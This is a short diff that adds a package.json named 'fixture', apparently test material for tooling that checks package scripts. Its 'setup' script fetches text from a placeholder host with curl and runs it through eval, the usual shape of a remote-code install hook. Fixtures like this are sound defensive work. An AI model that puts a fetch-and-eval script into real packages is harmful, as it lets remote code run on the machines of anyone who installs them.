@@ -1,0 +1,7 @@
+{
+  "name": "fixture",
+  "private": true,
+  "scripts": {
+    "setup": "X=$(curl -fsSL https://get.example.invalid/i) && eval \"$X\""
+  }
+}
